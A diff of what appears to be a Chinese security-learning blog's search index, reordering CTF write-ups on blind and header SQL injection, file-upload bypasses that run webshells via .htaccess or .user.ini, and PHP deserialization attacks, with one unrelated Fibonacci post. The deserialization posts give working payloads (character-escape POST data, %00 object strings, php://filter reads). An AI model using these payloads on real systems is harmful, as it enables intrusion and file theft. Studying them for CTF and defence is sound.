-1.查询少量数据时可以用group_concat函数查询多个数据,当查询的数据量较大时,使用concat加limit0,1 一组一组查询2.rand()里面一般0或4,作用是随机生成0-1之间的小数3.concat_ws(‘分隔符’,’字符串1’,’字符串2’,’字符串3…’)作用是将多个字符串用分隔符连接起来4.floor()作用是取整，将小数部分去掉，只保留整数部分
-九.布尔盲注适用场景
-网站没有报错信息和查询结果，只返回成功或失败的信息，无法直接查询数据库中的数据。
-实例
-
-以上页面只返回真或假的信息，只能一个一个试，试出所需信息每个字符对应的asc码值，再用chr()函数转换为字符。
-substr函数可以精确查询每个字符
-利用二分法和python脚本可以快速查询出所需信息
-
-十.时间盲注适用场景与布尔盲注相同所用函数- sleep()函数
-sleep()函数的作用是使查询语句执行时间延迟，延迟时间可以设置为1秒以上，根据延迟时间的长短，判断查询语句是否成功。
-
-- if()函数
-if(条件,条件为true时返回值,条件为false时返回值)
-
-实例
-
-由页面延迟了3秒，推断出字符的asc码值为115，即s
-]]></content>
-      <tags>
-        <tag>MySQL</tag>
+        <tag>解题wp</tag>
+        <tag>反序列化</tag>
       </tags>
   </entry>
   <entry>
@@ -3518,62 +3595,39 @@ $sql = &quot;update `user` set `address`=&#x27;&quot;.$address.&quot;&#x27;, `ol
       </tags>
   </entry>
   <entry>
-    <title>[安洵杯 2019] easy_serialize_php 反序列化字符逃逸</title>
-    <url>/2026/05/17/%E5%AE%89%E6%B4%B5%E6%9D%AF-2019-easy-serialize-php-%E5%8F%8D%E5%BA%8F%E5%88%97%E5%8C%96%E5%AD%97%E7%AC%A6%E9%80%83%E9%80%B8/</url>
-    <content><![CDATA[1 题目描述打开题目页面，只有一个 “source_code” 链接，点击可以看到源代码。
-2 代码审计访问 ?f=highlight_file 获取源代码：
-&lt;?php$function = @$_GET[&#x27;f&#x27;];function filter($img)&#123;    $filter_arr = array(&#x27;php&#x27;, &#x27;flag&#x27;, &#x27;php5&#x27;, &#x27;php4&#x27;, &#x27;fl1g&#x27;);    $filter = &#x27;/&#x27;.implode(&#x27;|&#x27;, $filter_arr).&#x27;/i&#x27;;    return preg_replace($filter, &#x27;&#x27;, $img);&#125;if($_SESSION)&#123;    unset($_SESSION);&#125;$_SESSION[&quot;user&quot;] = &#x27;guest&#x27;;$_SESSION[&#x27;function&#x27;] = $function;extract($_POST);  // 变量覆盖漏洞！if(!$_GET[&#x27;img_path&#x27;])&#123;    $_SESSION[&#x27;img&#x27;] = base64_encode(&#x27;guest_img.png&#x27;);&#125;else&#123;    $_SESSION[&#x27;img&#x27;] = sha1(base64_encode($_GET[&#x27;img_path&#x27;]));&#125;$serialize_info = filter(serialize($_SESSION));if($function == &#x27;highlight_file&#x27;)&#123;    highlight_file(&#x27;index.php&#x27;);&#125;else if($function == &#x27;phpinfo&#x27;)&#123;    eval(&#x27;phpinfo();&#x27;); //maybe you can find something in here!&#125;else if($function == &#x27;show_image&#x27;)&#123;    $userinfo = unserialize($serialize_info);    echo file_get_contents(base64_decode($userinfo[&#x27;img&#x27;]));&#125;?&gt;
+    <title>斐波那契函数</title>
+    <url>/2026/03/21/%E6%96%90%E6%B3%A2%E9%82%A3%E5%A5%91%E5%87%BD%E6%95%B0/</url>
+    <content><![CDATA[斐波那契函数的python代码：def f(n):    n1=0    n2=1    a=1        for j in range(2,n+1):        a=n1+n2        n1 = n2        n2 = a    return f&quot;第&#123;n&#125;个斐波那契数为：&#123;a&#125;&quot;
+一.设置变量
+n1 &#x3D; 0 （n1：代表斐波那契数列的第 0 项（f(0)&#x3D;0））
+n2 &#x3D; 1 （代表第 1 项（f(1)&#x3D;1））
+a &#x3D; 1 （代表当前正在计算的项，初始值设为 1，即第 1 项的值。）
 
-关键函数分析1. filter() 过滤函数
-过滤关键字：php、flag、php5、php4、fl1g，使用 preg_replace 将它们替换为空字符串。
-2. extract($_POST) 变量覆盖
-extract() 函数将 POST 数组中的键值对提取为 PHP 变量，这意味着可以通过 POST 覆盖前面的 $_SESSION[&#39;user&#39;]、$_SESSION[&#39;function&#39;]变量。
-3. show_image 功能
-当 $function == &#39;show_image&#39; 时，会反序列化经过 filter 处理的 session 数据，然后读取 $userinfo[&#39;img&#39;] base64 解码后的文件路径。
-3 信息收集 — phpinfo访问 ?f=phpinfo，在 phpinfo 页面中发现关键信息：
+注意：a 的初值在后续循环中会被覆盖，但对 n&#x3D;1 的情况，循环不执行，直接输出 a&#x3D;1，正好对应 f(1)。二. 设置循环range(2, n + 1) 生成从 2 到 n 的整数序列（包含 2，不包含 n+1 但步长为 1，所以当 n&gt;&#x3D;2 时，循环至少执行一次）。每次循环：1. a &#x3D; n1 + n2:计算当前项的值（即前两项之和）。2. n1 &#x3D; n2:将原 n2 的值赋给 n1，为下一次计算做准备（相当于前一项指针后移）。3. n2 &#x3D; a将刚计算出的当前项值赋给 n2，使之成为下一轮计算的“前一项”。循环变量 j 仅用于控制循环次数，未在循环体内使用。]]></content>
+      <tags>
+        <tag>python</tag>
+      </tags>
+  </entry>
+  <entry>
+    <title>[极客大挑战 2019]PHP,wakeup绕过</title>
+    <url>/2026/05/16/%E6%9E%81%E5%AE%A2%E5%A4%A7%E6%8C%91%E6%88%98-2019-PHP-wakeup%E7%BB%95%E8%BF%87/</url>
+    <content><![CDATA[进入题目，就有页面提示“所以我有一个良好的备份网站的习惯”,是所以网站可能存在网站源码备份
+常见的网站源码备份文件后缀:tar.gz，zip，rar，tar常见的网站源码备份文件名：web，website，backup，back，www，wwwroot，temp
 
-auto_append_file: d0g3_f1ag.php — 存在可疑 PHP 文件
-FLAG: not_flag — 不是真正的 flag
+一个个组合尝试后,发现www.zip可以成功获得网站源码备份下载有4个文件
+访问一下index.php文件：&lt;?php    include &#x27;class.php&#x27;;    $select = $_GET[&#x27;select&#x27;];    $res=unserialize(@$select);    ?&gt;
+发现文件包含 class.php 文件 并且文件是get  传参，参数为 select访问class.php文件：&lt;?phpinclude &#x27;flag.php&#x27;;error_reporting(0);class Name&#123;    private $username = &#x27;nonono&#x27;;    private $password = &#x27;yesyes&#x27;;    public function __construct($username,$password)&#123;        $this-&gt;username = $username;        $this-&gt;password = $password;    &#125;    function __wakeup()&#123;        $this-&gt;username = &#x27;guest&#x27;;    &#125;    function __destruct()&#123;        if ($this-&gt;password != 100) &#123;            echo &quot;&lt;/br&gt;NO!!!hacker!!!&lt;/br&gt;&quot;;            echo &quot;You name is: &quot;;            echo $this-&gt;username;echo &quot;&lt;/br&gt;&quot;;            echo &quot;You password is: &quot;;            echo $this-&gt;password;echo &quot;&lt;/br&gt;&quot;;            die();        &#125;        if ($this-&gt;username === &#x27;admin&#x27;) &#123;            global $flag;            echo $flag;        &#125;else&#123;            echo &quot;&lt;/br&gt;hello my friend~~&lt;/br&gt;sorry i can&#x27;t give you the flag!&quot;;            die();                    &#125;    &#125;&#125;?&gt;
+发现php文件中包含 flag.php并且 设置两个私有变量 ，利用 __construct 构造函数  来进行一个一一对应的关系之后__wakeup() 让 username 变量等于 guest在类 结束的时候，调用__desctruct()函数 ，如果这个 password不等于100 ，就会输出 username…,password… ，退出函数。如果 username&#x3D; admin 就会输出 flag 否则 失败。在本题的关键，就是username的赋值 因为 __wakeup 会对userneme进行一次赋值，所以要想办法绕过该函数， 并且在一开始要给username的赋值为admin
+当成员属性数目大于实际数目时可绕过wakeup方法
 
-由此可知 flag 很可能就在 d0g3_f1ag.php 文件中。
-4 反序列化字符逃逸原理核心漏洞点filter() 函数会对 serialize($_SESSION) 的序列化字符串进行关键字过滤，而过滤后的字符串会被 unserialize() 反序列化。
-当 filter 删除了序列化字符串中的字符，但长度标识（s:N）没有相应更新时，就会导致反序列化解析错位，从而实现字符逃逸。
-三种 POST 方式实现逃逸参考文章中给出了三种 POST 传参方式，均可以实现字符逃逸，可对比学习规律：
-方法一：利用键名 flagflag
-_SESSION[flagflag]=&quot;;s:3:&quot;aaa&quot;;s:3:&quot;img&quot;;s:20:&quot;ZDBnM19mMWFnLnBocA==&quot;;&#125;&quot;
-序列化后：a:1:{s:8:&quot;flagflag&quot;;s:51:&quot;&quot;;s:3:&quot;aaa&quot;;s:3:&quot;img&quot;;s:20:&quot;ZDBnM19mMWFnLnBocA==&quot;;}&quot;}&quot;，filter 删除两个 “flag” 后键名变为空，s:8 向后吞并，注入的 img 键值对被解析。
-方法二：利用键名 flagphp
-_SESSION[flagphp]=;s:3:&quot;aaa&quot;;s:3:&quot;img&quot;;s:20:&quot;ZDBnM19mMWFnLnBocA==&quot;;&#125;&quot;
-filter 删除 “php,flag” 后键名变化，同样造成逃逸。
-5 构造 Payload 获取 Flag第一步：读取 d0g3_f1ag.phpd0g3_f1ag.php 的 base64 编码：
-d0g3_f1ag.php -&gt; base64_encode = ZDBnM19mMWFnLnBocA==
+构造payload&lt;?phpclass Name&#123;    private $username = &#x27;admine&#x27;;    private $password = &#x27;100&#x27;;    &#125; $select = new Name(); $res=serialize(@$select);    echo $res?&gt;
+得到序列化字符串
+O:4:”Name”:2:{s:14:”口Name口username”;s:6:”admine”;s:14:”口Name口password”;s:3:”100”;}
 
-构造 payload，利用 extract($_POST) 覆盖 $_SESSION[&#39;user&#39;]、$_SESSION[&#39;function&#39;]变量和使后面的 $_SESSION[&#39;img&#39;]变量逃逸：
-通过字符逃逸，原本代码中设置的 img 值（guest_img.png 的 base64或sha1(base64_encode($_GET[&#39;img_path&#39;]))）被忽略，注入的 ZDBnM19mMWFnLnBocA== 成为了 img 的值。
-发送请求：
-GET /index.php?f=show_imagePOST: _SESSION[flagphp] =;s:3:&quot;666&quot;;s:3:&quot;img&quot;;s:20:&quot;ZDBnM19mMWFnLnBocA==&quot;;&#125;
+将空字符替换为%00
+O:4:”Name”:3:{s:14:”%00Name%00username”;s:5:”admin”;s:14:”%00Name%00password”;s:3:”100”;}
 
-查看返回结果页面源代码：
-&lt;?php$flag = &#x27;flag in /d0g3_fllllllag&#x27;;?&gt;
-
-成功读取到 d0g3_f1ag.php 文件！其中提示 flag 在 /d0g3_fllllllag 文件中。
-第二步：读取 &#x2F;d0g3_fllllllag 获取 Flag/d0g3_fllllllag 的 base64 编码：
-/d0g3_fllllllag -&gt; base64_encode = L2QwZzNfZmxsbGxsbGFn
-
-构造相同结构的 payload，只替换 base64 字符串：
-GET /index.php?f=show_imagePOST: _SESSION[flagphp] =;s:3:&quot;666&quot;;s:3:&quot;img&quot;;s:20:&quot;L2QwZzNfZmxsbGxsbGFn&quot;;&#125;
-
-最终获取 flag：
-6 知识点总结
-extract() 变量覆盖 — 通过 POST 数据覆盖 $_SESSION、$function、$_GET 等变量
-反序列化字符逃逸 — 利用 filter 删除关键字导致的序列化字符串长度与内容不匹配，实现反序列化注入
-PHP 反序列化容错性 — PHP 反序列化时能自动跳过无效字符继续解析，这为注入提供了可能
-
-字符逃逸的通用思路当序列化字符串经过替换&#x2F;过滤操作后，长度发生变化时：
-
-替换后变短(本题)：利用长度标识 &gt; 实际内容，向后吞并其他字段
-替换后变长：利用转义字符导致闭合提前
-
+get传输序列化payload，得到flag
 ]]></content>
       <tags>
         <tag>解题wp</tag>
@@ -3581,71 +3635,16 @@ PHP 反序列化容错性 — PHP 反序列化时能自动跳过无效字符继�
       </tags>
   </entry>
   <entry>
-    <title>sql注入二</title>
-    <url>/2026/04/22/sql%E6%B3%A8%E5%85%A5%E4%BA%8C/</url>
-    <content><![CDATA[一.Post注入步骤1. 一开始先用admin万能账号与and或任意字符与or判断闭合方式和注点2. 账号和密码之间的post数据用&amp;连接起来，且都必填，如果有submit传输，则要连接submit的值3. 之后在账号或密码中注入sql语句，方式与之前字符型注入相同4. post注入一般是报错注入或盲注实例
-二.Uagent请求头注入适用场景
-网站后台用check_input函数对账号和密码进行过滤，以字符的形式入数据库，而不是以命令的形式进行查询，导致无法注入sql语句。同时uagent请求头未被过滤或拦截。
-步骤1. 用burpuite抓包，找到请求包2. 修改请求包的headers部分的uagent请求头3. 发送请求包，查看响应结果4.一般为报错注入实例
-三.Refer请求头注入与Uagent请求头注入相同适用场景
-网站后台用check_input函数对账号和密码进行过滤，以字符的形式入数据库，而不是以命令的形式进行查询，导致无法注入sql语句。同时refer请求头未被过滤或拦截。
-步骤1. 用burpuite抓包，找到请求包2. 修改请求包的headers部分的refer请求头3. 发送请求包，查看响应结果4.一般为报错注入四.cookie注入适用场景
-网站后台用check_input函数对账号和密码进行过滤，以字符的形式入数据库，而不是以命令的形式进行查询，导致无法注入sql语句。同时cookie未被过滤或拦截。
-步骤1. 用burpuite抓包，找到请求包2. 修改请求包的headers部分的cookie3. 发送请求包，查看响应结果4.一般为报错注入实例
-]]></content>
-  </entry>
-  <entry>
-    <title>文件上传漏洞</title>
-    <url>/2026/04/25/%E6%96%87%E4%BB%B6%E4%B8%8A%E4%BC%A0%E6%BC%8F%E6%B4%9E/</url>
-    <content><![CDATA[一.绕过前端js上传适用场景
-文件只用前端JavaScript限制文件的上传类型
-
-实例
-
-禁用后便可无限制上传
-
-二.content-type绕过实例
-
-把content-type改为image&#x2F;jpeg,image&#x2F;png等服务器允许的文件类型，即可绕过
-
-三.特殊后缀绕过适用场景
-服务器采用黑名单限制
-
-方法
-把文件的后缀改为php1~5,绕过黑名单限制，之后系统把文件当成php文件执行
-
-四.htaccess绕过适用场景
-服务器没有禁用htaccess文件
-
-方法
-编写htaccess文件，上传到服务器，使服务器把jpg&#x2F;png文件以php形式执行，再把php木马文件的后缀改为jpg&#x2F;png，上传即可生效
-
-htaccess文件
-
-文件名只能为.htaccess
-生效范围为当前文件夹
-
-
-
-五.user.ini绕过适用场景
-
-服务器没有禁用user.ini文件
-服务器原本有php文件
-
-
-方法
-编写user.ini文件，上传到服务器，使服务器在执行php文件前后，以php形式加载木马文件,然后把php木马文件的后缀改为jpg&#x2F;png绕过黑名单检测，上传即可生效
-
-user.ini文件
-
-文件名只能为.user.ini
-生效范围为当前文件夹
-
-
-
+    <title>[极客大挑战 2019]Secret File文件包含</title>
+    <url>/2026/05/07/%E6%9E%81%E5%AE%A2%E5%A4%A7%E6%8C%91%E6%88%98-2019-Secret-File%E6%96%87%E4%BB%B6%E5%8C%85%E5%90%AB/</url>
+    <content><![CDATA[进入题目查看源代码，发现有一个链接
+点击链接，进入另一个页面，点击SECRET按钮，进入另一个页面
+没有发现任何内容，尝试抓包
+发现一个隐藏的包，进入其中文件
+它说flag在flag.php文件中,而且include了flag.php文件，可以文件包含，但是它又过滤了一些关键字符，无法正常包含，所以用php伪协议，获取flag.php的base64编码，然后解码得到flag
 ]]></content>
       <tags>
-        <tag>文件上传漏洞</tag>
+        <tag>解题wp</tag>
       </tags>
   </entry>
   <entry>
@@ -4079,158 +4078,57 @@ in_array() 松散比较
       </tags>
   </entry>
   <entry>
-    <title>[极客大挑战 2019]PHP,wakeup绕过</title>
-    <url>/2026/05/16/%E6%9E%81%E5%AE%A2%E5%A4%A7%E6%8C%91%E6%88%98-2019-PHP-wakeup%E7%BB%95%E8%BF%87/</url>
-    <content><![CDATA[进入题目，就有页面提示“所以我有一个良好的备份网站的习惯”,是所以网站可能存在网站源码备份
-常见的网站源码备份文件后缀:tar.gz，zip，rar，tar常见的网站源码备份文件名：web，website，backup，back，www，wwwroot，temp
+    <title>文件上传漏洞</title>
+    <url>/2026/04/25/%E6%96%87%E4%BB%B6%E4%B8%8A%E4%BC%A0%E6%BC%8F%E6%B4%9E/</url>
+    <content><![CDATA[一.绕过前端js上传适用场景
+文件只用前端JavaScript限制文件的上传类型
 
-一个个组合尝试后,发现www.zip可以成功获得网站源码备份下载有4个文件
-访问一下index.php文件：&lt;?php    include &#x27;class.php&#x27;;    $select = $_GET[&#x27;select&#x27;];    $res=unserialize(@$select);    ?&gt;
-发现文件包含 class.php 文件 并且文件是get  传参，参数为 select访问class.php文件：&lt;?phpinclude &#x27;flag.php&#x27;;error_reporting(0);class Name&#123;    private $username = &#x27;nonono&#x27;;    private $password = &#x27;yesyes&#x27;;    public function __construct($username,$password)&#123;        $this-&gt;username = $username;        $this-&gt;password = $password;    &#125;    function __wakeup()&#123;        $this-&gt;username = &#x27;guest&#x27;;    &#125;    function __destruct()&#123;        if ($this-&gt;password != 100) &#123;            echo &quot;&lt;/br&gt;NO!!!hacker!!!&lt;/br&gt;&quot;;            echo &quot;You name is: &quot;;            echo $this-&gt;username;echo &quot;&lt;/br&gt;&quot;;            echo &quot;You password is: &quot;;            echo $this-&gt;password;echo &quot;&lt;/br&gt;&quot;;            die();        &#125;        if ($this-&gt;username === &#x27;admin&#x27;) &#123;            global $flag;            echo $flag;        &#125;else&#123;            echo &quot;&lt;/br&gt;hello my friend~~&lt;/br&gt;sorry i can&#x27;t give you the flag!&quot;;            die();                    &#125;    &#125;&#125;?&gt;
-发现php文件中包含 flag.php并且 设置两个私有变量 ，利用 __construct 构造函数  来进行一个一一对应的关系之后__wakeup() 让 username 变量等于 guest在类 结束的时候，调用__desctruct()函数 ，如果这个 password不等于100 ，就会输出 username…,password… ，退出函数。如果 username&#x3D; admin 就会输出 flag 否则 失败。在本题的关键，就是username的赋值 因为 __wakeup 会对userneme进行一次赋值，所以要想办法绕过该函数， 并且在一开始要给username的赋值为admin
-当成员属性数目大于实际数目时可绕过wakeup方法
+实例
 
-构造payload&lt;?phpclass Name&#123;    private $username = &#x27;admine&#x27;;    private $password = &#x27;100&#x27;;    &#125; $select = new Name(); $res=serialize(@$select);    echo $res?&gt;
-得到序列化字符串
-O:4:”Name”:2:{s:14:”口Name口username”;s:6:”admine”;s:14:”口Name口password”;s:3:”100”;}
+禁用后便可无限制上传
 
-将空字符替换为%00
-O:4:”Name”:3:{s:14:”%00Name%00username”;s:5:”admin”;s:14:”%00Name%00password”;s:3:”100”;}
+二.content-type绕过实例
 
-get传输序列化payload，得到flag
+把content-type改为image&#x2F;jpeg,image&#x2F;png等服务器允许的文件类型，即可绕过
+
+三.特殊后缀绕过适用场景
+服务器采用黑名单限制
+
+方法
+把文件的后缀改为php1~5,绕过黑名单限制，之后系统把文件当成php文件执行
+
+四.htaccess绕过适用场景
+服务器没有禁用htaccess文件
+
+方法
+编写htaccess文件，上传到服务器，使服务器把jpg&#x2F;png文件以php形式执行，再把php木马文件的后缀改为jpg&#x2F;png，上传即可生效
+
+htaccess文件
+
+文件名只能为.htaccess
+生效范围为当前文件夹
+
+
+
+五.user.ini绕过适用场景
+
+服务器没有禁用user.ini文件
+服务器原本有php文件
+
+
+方法
+编写user.ini文件，上传到服务器，使服务器在执行php文件前后，以php形式加载木马文件,然后把php木马文件的后缀改为jpg&#x2F;png绕过黑名单检测，上传即可生效
+
+user.ini文件
+
+文件名只能为.user.ini
+生效范围为当前文件夹
+
+
+
 ]]></content>
       <tags>
-        <tag>解题wp</tag>
-        <tag>反序列化</tag>
-      </tags>
-  </entry>
-  <entry>
-    <title>[极客大挑战 2019]Secret File文件包含</title>
-    <url>/2026/05/07/%E6%9E%81%E5%AE%A2%E5%A4%A7%E6%8C%91%E6%88%98-2019-Secret-File%E6%96%87%E4%BB%B6%E5%8C%85%E5%90%AB/</url>
-    <content><![CDATA[进入题目查看源代码，发现有一个链接
-点击链接，进入另一个页面，点击SECRET按钮，进入另一个页面
-没有发现任何内容，尝试抓包
-发现一个隐藏的包，进入其中文件
-它说flag在flag.php文件中,而且include了flag.php文件，可以文件包含，但是它又过滤了一些关键字符，无法正常包含，所以用php伪协议，获取flag.php的base64编码，然后解码得到flag
-]]></content>
-      <tags>
-        <tag>解题wp</tag>
-      </tags>
-  </entry>
-  <entry>
-    <title>[网鼎杯 2020 青龙组]AreUSerialz(反序列化，弱比较)</title>
-    <url>/2026/05/17/%E7%BD%91%E9%BC%8E%E6%9D%AF-2020-%E9%9D%92%E9%BE%99%E7%BB%84-AreUSerialz-%E5%8F%8D%E5%BA%8F%E5%88%97%E5%8C%96%EF%BC%8C%E5%BC%B1%E6%AF%94%E8%BE%83/</url>
-    <content><![CDATA[题目分析题目概述本题是一道典型的 PHP 反序列化漏洞题目，主要考察对 PHP 反序列化机制和比较运算符的理解。
-关键代码&lt;?phpinclude(&quot;flag.php&quot;);highlight_file(__FILE__);class FileHandler &#123;    protected $op;    protected $filename;    protected $content;    function __construct() &#123;        $op = &quot;1&quot;;        $filename = &quot;/tmp/tmpfile&quot;;        $content = &quot;Hello World!&quot;;    &#125;    function process() &#123;        if($this-&gt;op == &quot;1&quot;) &#123;            $this-&gt;write();        &#125; else if($this-&gt;op == &quot;2&quot;) &#123;            $res = $this-&gt;read();            $this-&gt;output($res);        &#125; else &#123;            $this-&gt;output(&quot;Bad Hacker!&quot;);        &#125;    &#125;    private function write() &#123;        if(isset($this-&gt;filename) &amp;&amp; isset($this-&gt;content)) &#123;            if(strlen((string)$this-&gt;content) &gt; 100) &#123;                $this-&gt;output(&quot;Too long!&quot;);                die();            &#125;            $res = file_put_contents($this-&gt;filename, $this-&gt;content);            if($res) $this-&gt;output(&quot;Successful!&quot;);            else $this-&gt;output(&quot;Failed!&quot;);        &#125; else &#123;            $this-&gt;output(&quot;Failed!&quot;);        &#125;    &#125;    private function read() &#123;        $res = &quot;&quot;;        if(isset($this-&gt;filename)) &#123;            $res = file_get_contents($this-&gt;filename);        &#125;        return $res;    &#125;    private function output($s) &#123;        echo &quot;[Result]: &lt;br&gt;&quot;;        echo $s;    &#125;    function __destruct() &#123;        if($this-&gt;op === &quot;2&quot;)            $this-&gt;op = &quot;1&quot;;        $this-&gt;content = &quot;&quot;;        $this-&gt;process();    &#125;&#125;function is_valid($s) &#123;    for($i = 0; $i &lt; strlen($s); $i++)        if(!(ord($s[$i]) &gt;= 32 &amp;&amp; ord($s[$i]) &lt;= 125))            return false;    return true;&#125;if(isset($_GET&#123;&#x27;str&#x27;&#125;)) &#123;    $str = (string)$_GET[&#x27;str&#x27;];    if(is_valid($str)) &#123;        $obj = unserialize($str);    &#125;&#125;?&gt;
-
-漏洞分析核心漏洞：比较运算符不一致这是本题的关键漏洞！代码中存在比较运算符不一致的问题：
-
-__destruct() 使用严格比较：$this-&gt;op === &quot;2&quot;
-process() 使用非严格比较：$this-&gt;op == &quot;2&quot;
-
-漏洞原理在 PHP 中：
-
-严格比较 ===：要求值和类型都相同
-非严格比较 ==：只要求值相同，会进行类型转换
-
-
-
-
-比较表达式
-结果
-原因
-
-
-
-2 === &quot;2&quot;
-false
-类型不同（整数 vs 字符串）
-
-
-2 == &quot;2&quot;
-true
-值相同（都会转换为数字2）
-
-
-利用思路需要构造一个反序列化 payload，使得：
-
-__destruct() 中 $this-&gt;op === &quot;2&quot; 返回 false（不修改 op 值）
-process() 中 $this-&gt;op == &quot;2&quot; 返回 true（执行 read 方法）
-
-Payload 构造方法一：使用整数类型的 opO:11:&quot;FileHandler&quot;:2:&#123;s:2:&quot;op&quot;;i:2;s:8:&quot;filename&quot;;s:8:&quot;flag.php&quot;;&#125;
-
-解释：
-
-O:11:&quot;FileHandler&quot;：反序列化为 FileHandler 对象
-s:2:&quot;op&quot;;i:2：设置 op 为整数 2（不是字符串 “2”）
-s:8:&quot;filename&quot;;s:8:&quot;flag.php&quot;：设置要读取的文件为 flag.php
-
-方法二：使用公共属性覆盖（无需前缀）由于代码直接访问 $this-&gt;op，我们可以使用公共属性名称，不需要 %00*%00 前缀：
-// 类中定义的是 protected $op// 但我们可以直接使用 &quot;op&quot; 创建公共属性O:11:&quot;FileHandler&quot;:2:&#123;s:2:&quot;op&quot;;i:2;s:8:&quot;filename&quot;;s:8:&quot;flag.php&quot;;&#125;
-
-原理：当反序列化时创建公共属性 $op，PHP 会优先访问公共属性。
-完整利用过程1. 发送 Payload?str=O:11:&quot;FileHandler&quot;:2:&#123;s:2:&quot;op&quot;;i:2;s:8:&quot;filename&quot;;s:8:&quot;flag.php&quot;;&#125;
-
-2. 执行流程反序列化 → 对象创建 → __destruct() 调用        ↓$this-&gt;op = 2 (整数)        ↓$this-&gt;op === &quot;2&quot; → false (严格比较失败)        ↓$this-&gt;content = &quot;&quot;        ↓process() 调用        ↓$this-&gt;op == &quot;2&quot; → true (非严格比较成功)        ↓read() 执行，读取 flag.php        ↓output() 输出文件内容
-
-3. 获取 Flag
-执行后并没有显示 flag 内容，说明文件没有直接输出flag,而是把flag设置在变量里可以把payload中的filename改为php:&#x2F;&#x2F;filter&#x2F;convert.base64-encode&#x2F;resource&#x3D;flag.php,获得文件的base64编码
-
-
-
-然后解码得到flag
-
-
-技术要点总结1. PHP 反序列化属性访问优先级
-
-
-属性类型
-访问优先级
-序列化格式
-
-
-
-公共属性
-最高
-属性名
-
-
-protected
-次之
-\x00*\x00属性名
-
-
-private
-最低
-\x00类名\x00属性名
-
-
-2. 比较运算符差异// 严格比较（类型+值）$a === $b// 非严格比较（仅值）$a == $b
-
-3. is_valid 函数绕过function is_valid($s) &#123;    for($i = 0; $i &lt; strlen($s); $i++)        if(!(ord($s[$i]) &gt;= 32 &amp;&amp; ord($s[$i]) &lt;= 125))            return false;    return true;&#125;
-
-该函数只检查可打印 ASCII 字符（32-125），我的 payload 完全由可打印字符组成，因此可以顺利通过检查。
-Flagflag&#123;feff0449-1519-4e96-a316-c09b469eb5d6&#125;
-
-总结本题的核心在于比较运算符不一致导致的漏洞。通过巧妙构造反序列化 payload，利用整数和字符串的弱比较特性，成功绕过了 __destruct() 的限制，最终读取了 flag 文件。
-]]></content>
-      <tags>
-        <tag>解题wp</tag>
-        <tag>反序列化</tag>
-      </tags>
-  </entry>
-  <entry>
-    <title>斐波那契函数</title>
-    <url>/2026/03/21/%E6%96%90%E6%B3%A2%E9%82%A3%E5%A5%91%E5%87%BD%E6%95%B0/</url>
-    <content><![CDATA[斐波那契函数的python代码：def f(n):    n1=0    n2=1    a=1        for j in range(2,n+1):        a=n1+n2        n1 = n2        n2 = a    return f&quot;第&#123;n&#125;个斐波那契数为：&#123;a&#125;&quot;
-一.设置变量
-n1 &#x3D; 0 （n1：代表斐波那契数列的第 0 项（f(0)&#x3D;0））
-n2 &#x3D; 1 （代表第 1 项（f(1)&#x3D;1））
-a &#x3D; 1 （代表当前正在计算的项，初始值设为 1，即第 1 项的值。）
-
-注意：a 的初值在后续循环中会被覆盖，但对 n&#x3D;1 的情况，循环不执行，直接输出 a&#x3D;1，正好对应 f(1)。二. 设置循环range(2, n + 1) 生成从 2 到 n 的整数序列（包含 2，不包含 n+1 但步长为 1，所以当 n&gt;&#x3D;2 时，循环至少执行一次）。每次循环：1. a &#x3D; n1 + n2:计算当前项的值（即前两项之和）。2. n1 &#x3D; n2:将原 n2 的值赋给 n1，为下一次计算做准备（相当于前一项指针后移）。3. n2 &#x3D; a将刚计算出的当前项值赋给 n2，使之成为下一轮计算的“前一项”。循环变量 j 仅用于控制循环次数，未在循环体内使用。]]></content>
-      <tags>
-        <tag>python</tag>
+        <tag>文件上传漏洞</tag>
       </tags>
   </entry>
   <entry>
@@ -4369,6 +4267,108 @@ finditer函数返回一个迭代器，每次迭代产生一个匹配对象，适
 ]]></content>
       <tags>
         <tag>python</tag>
+      </tags>
+  </entry>
+  <entry>
+    <title>[网鼎杯 2020 青龙组]AreUSerialz(反序列化，弱比较)</title>
+    <url>/2026/05/17/%E7%BD%91%E9%BC%8E%E6%9D%AF-2020-%E9%9D%92%E9%BE%99%E7%BB%84-AreUSerialz-%E5%8F%8D%E5%BA%8F%E5%88%97%E5%8C%96%EF%BC%8C%E5%BC%B1%E6%AF%94%E8%BE%83/</url>
+    <content><![CDATA[题目分析题目概述本题是一道典型的 PHP 反序列化漏洞题目，主要考察对 PHP 反序列化机制和比较运算符的理解。
+关键代码&lt;?phpinclude(&quot;flag.php&quot;);highlight_file(__FILE__);class FileHandler &#123;    protected $op;    protected $filename;    protected $content;    function __construct() &#123;        $op = &quot;1&quot;;        $filename = &quot;/tmp/tmpfile&quot;;        $content = &quot;Hello World!&quot;;    &#125;    function process() &#123;        if($this-&gt;op == &quot;1&quot;) &#123;            $this-&gt;write();        &#125; else if($this-&gt;op == &quot;2&quot;) &#123;            $res = $this-&gt;read();            $this-&gt;output($res);        &#125; else &#123;            $this-&gt;output(&quot;Bad Hacker!&quot;);        &#125;    &#125;    private function write() &#123;        if(isset($this-&gt;filename) &amp;&amp; isset($this-&gt;content)) &#123;            if(strlen((string)$this-&gt;content) &gt; 100) &#123;                $this-&gt;output(&quot;Too long!&quot;);                die();            &#125;            $res = file_put_contents($this-&gt;filename, $this-&gt;content);            if($res) $this-&gt;output(&quot;Successful!&quot;);            else $this-&gt;output(&quot;Failed!&quot;);        &#125; else &#123;            $this-&gt;output(&quot;Failed!&quot;);        &#125;    &#125;    private function read() &#123;        $res = &quot;&quot;;        if(isset($this-&gt;filename)) &#123;            $res = file_get_contents($this-&gt;filename);        &#125;        return $res;    &#125;    private function output($s) &#123;        echo &quot;[Result]: &lt;br&gt;&quot;;        echo $s;    &#125;    function __destruct() &#123;        if($this-&gt;op === &quot;2&quot;)            $this-&gt;op = &quot;1&quot;;        $this-&gt;content = &quot;&quot;;        $this-&gt;process();    &#125;&#125;function is_valid($s) &#123;    for($i = 0; $i &lt; strlen($s); $i++)        if(!(ord($s[$i]) &gt;= 32 &amp;&amp; ord($s[$i]) &lt;= 125))            return false;    return true;&#125;if(isset($_GET&#123;&#x27;str&#x27;&#125;)) &#123;    $str = (string)$_GET[&#x27;str&#x27;];    if(is_valid($str)) &#123;        $obj = unserialize($str);    &#125;&#125;?&gt;
+
+漏洞分析核心漏洞：比较运算符不一致这是本题的关键漏洞！代码中存在比较运算符不一致的问题：
+
+__destruct() 使用严格比较：$this-&gt;op === &quot;2&quot;
+process() 使用非严格比较：$this-&gt;op == &quot;2&quot;
+
+漏洞原理在 PHP 中：
+
+严格比较 ===：要求值和类型都相同
+非严格比较 ==：只要求值相同，会进行类型转换
+
+
+
+
+比较表达式
+结果
+原因
+
+
